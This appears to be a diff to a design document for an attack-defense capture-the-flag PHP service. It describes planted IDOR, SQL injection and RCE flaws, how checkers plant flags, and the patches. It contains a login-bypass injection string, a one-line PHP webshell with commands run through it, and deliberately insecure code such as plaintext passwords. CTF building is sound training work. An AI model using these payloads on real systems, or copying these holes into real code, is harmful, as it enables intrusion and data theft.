@@ -34,10 +34,10 @@ feature, and the bug is how an attacker reads it back:
 
 - **idor** -> checker pins the flag to a fixed order id (9873) each round; attacker reads it
   at `/order?id=9873` via the missing ownership check (hint: the spongebob comment).
-- **sqli** -> checker saves the flag as its private note; attacker logs in as `admin` via
-  the login injection and reads every note at `/admin`.
-- **rce** -> checker opens a support ticket whose message is the flag; attacker uploads a
-  `.txt` webshell, gets it `include`d, and reads the flag out of `data/shop.db`.
+- **sqli** -> checker saves the flag as the CONTENT of a file on the Files page; attacker
+  logs in as `admin` via the login injection and reads every user's file content at `/admin`.
+- **rce** -> checker saves a file whose NAME is the flag; attacker uploads a `.txt` webshell
+  on the Files page, gets it `include`d, and reads the flag from the uploads directory.
 
 All three `checkers/<vuln>/checker.py` have working `check`/`put`/`get`, tested end to end
 (flag planted, stolen via the bug, and still readable by the owner after a correct patch).
@@ -60,13 +60,13 @@ password: ' OR '1'='1' --;
 ```
 
 That makes the WHERE always true and returns the first row (`admin`, id 1). Then open
-`/admin`, which is admin-only and lists every user's saved note. One of those notes is
-the checker's planted flag, `cyberhax{5ql1_l0g1n_byp455_<digits>}`.
+`/admin`, which is admin-only and dumps the CONTENTS of every user's saved files. One of
+those files holds the checker's planted flag, `cyberhax{5ql1_l0g1n_byp455_<digits>}`.
 
 **Flag:** planted at runtime by `checkers/sqli/checker.py`. Each round the checker
-registers a normal user and saves the flag as its private note (`/account`). A normal
-user can only see their own note; only `admin` sees all of them at `/admin`. The checker
-never logs in as admin and never uses `/admin`, so patching the sqli does not break it.
+registers a normal user and uploads a text file whose content is the flag (Files page,
+`/account`). A normal user can only open their own files; only `admin` reads everyone's at
+`/admin`. The checker never logs in as admin, so patching the sqli does not break it.
 
 **Patch:** parameterise the login query.
 
@@ -115,49 +115,47 @@ Verified end to end: unpatched, an attacker reads the planted order; patched, th
 
 ## 3. Unrestricted upload + unsafe include -> RCE (IMPLEMENTED - rotating flag)
 
-Same intended solution as before (upload a webshell, get it `include`d, run commands),
-but the flag is now read out of the running service at runtime instead of a static file.
+Upload a webshell, get it `include`d, run commands - then read the flag out of the running
+box. Lives on the **Files** page now (the old support ticket feature was removed).
 
-**Where:** the support ticket feature (`/support*`, `views/support_view.php`).
-
-- `POST /support` attaches a file with only a size check - no extension or content check.
-- `GET /support/view?id=N` `include`s the attachment if its name ends in `.txt`, so any
-  `<?php ?>` in it runs.
+**Where:** `lib.php` `file_save()` saves any uploaded file with no extension/content check;
+`views/file.php` (route `GET /account/file?id=N`) `include`s a saved file when its name ends
+in `.txt`, so any `<?php ?>` in it runs.
 
 **Exploit:**
 
-1. Register and log in (normal account is fine now that registration is back).
-2. Submit a ticket with a `.txt` attachment containing:
+1. Register and log in.
+2. On the Files page (`/account`) upload a `.txt` file containing:
    ```php
    <?php system($_GET['c']); ?>
    ```
-3. Open the ticket with a `c` parameter to run commands. The flag lives in the service's
-   database (the checker plants it as a ticket message each round), so read it out:
+3. Open it (`/account/file?id=<id>&c=...`) to run commands. The rce flag is a saved file
+   whose NAME is the flag, so list the uploads directory:
    ```
-   /support/view?id=<id>&c=grep -ao 'cyberhax{[a-z0-9_]*}' data/shop.db
+   /account/file?id=<id>&c=ls public/uploads
    ```
-   giving `cyberhax{rc3_d3v_n0t3_<digits>}`.
+   giving `<random>_cyberhax{rc3_d3v_n0t3_<digits>}.txt`.
 
-**Flag:** planted by `checkers/rce/checker.py` (register -> open a ticket whose message is
-the flag). `get` reads its own ticket back the normal way, so patching the upload/include
-does not break the checker.
+**Flag:** planted by `checkers/rce/checker.py` (register -> upload a file *named* with the
+flag, innocuous content). `get` reads the filename back from its own Files list, so patching
+upload/include does not break the checker.
 
-**Heads-up (design choice):** RCE reads the whole sqlite db, which also holds the idor
-order addresses and the sqli notes - so RCE on a box yields all three services' flags at
-once. ForcAD credits each flag to the right task automatically, and it's realistic (RCE is
-king), but it means a box with RCE open leaks everything. If you'd rather keep the three
-strictly separate, tell me and I can isolate each task's flag store.
+**Why name, not content:** the sqli admin page dumps file *contents*, so if the rce flag were
+file content, becoming admin (sqli) would also hand over the rce flag. Putting the rce flag in
+the filename (which the admin page does not show) keeps the two tasks distinct: sqli reads
+contents, rce reads names via code-exec. (RCE can of course read everything on the box - that
+is fine, RCE is king - but sqli alone no longer yields the rce flag.)
 
 **Patch:** either closes it; do both.
 
 ```php
-// ticket_create(): allowlist extensions
-$ext = strtolower(pathinfo($file['name'], PATHINFO_EXTENSION));
+// file_save(): allowlist extensions
+$ext = strtolower(pathinfo($name, PATHINFO_EXTENSION));
 if (!in_array($ext, ['png', 'jpg', 'jpeg', 'gif', 'txt'], true)) { return null; }
 ```
 
 ```php
-// support_view.php: print, never include
+// views/file.php: print, never include
 echo nl2br(e(file_get_contents($path)));
 ```
 
@@ -167,7 +165,8 @@ Passwords are stored plaintext in the `users.password` column on purpose - it ma
 login injectable via the password field and is a fair extra finding. Registration is
 enabled so players and the checkers can create normal accounts; `admin` can't be
 registered (it already exists) and its password is random and rotated each start, so the
-only way into admin is the sqli.
+only way into admin is the sqli. The admin page (`/admin`) dumps every user's saved file
+contents - that is the sqli payoff.
 
 ## What the RCE actually gives a player
 
